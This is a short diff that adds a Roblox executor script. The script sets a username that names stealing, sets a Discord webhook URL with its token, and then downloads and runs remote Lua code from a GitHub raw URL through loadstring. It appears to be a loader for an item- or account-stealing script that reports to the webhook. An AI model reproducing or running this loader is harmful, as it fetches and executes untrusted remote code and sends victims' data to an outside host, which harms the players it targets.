@@ -1,0 +1,4 @@
+getgenv().User = "stealbrainrot478"
+getgenv().Webhook = "https://discord.com/api/webhooks/1403861968573698148/-AsFeMkwh40FlUrQlv0uLNI8MrWdBFrIm2YlDazUyEvlvOlLPIXTMIb2W7PoJ74mBRAi"
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Moonestr/GaG/refs/heads/main/vAzure", true))()
